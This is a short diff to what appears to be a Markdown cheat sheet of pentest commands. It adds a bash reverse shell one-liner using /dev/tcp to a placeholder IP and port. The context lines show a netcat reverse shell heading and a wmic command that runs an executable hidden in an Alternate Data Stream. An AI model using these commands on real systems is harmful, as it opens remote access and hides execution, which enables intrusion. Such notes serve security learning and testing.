@@ -364,7 +364,7 @@ The next is a way to create a netcat shell using Python
 
 `Get-FileHash -Algorithm MD5 file.txt`
 
-Getting information about the Alternate Data Streams (ADS), where ADS allows files to contain more than one stream of data
+`Getting information about the Alternate Data Streams (ADS), where ADS allows files to contain more than one stream of data
 `Get-Item -Path file.exe -Stream *`
 
 Getting a reverse shell netcat 
@@ -374,3 +374,7 @@ Getting a reverse shell netcat
 # others
 
 `wmic process call create $(Resolve-Path file.exe:streamname)`
+
+bash shell
+
+`bash -i >& /dev/tcp/IP/PORT 0>&1`
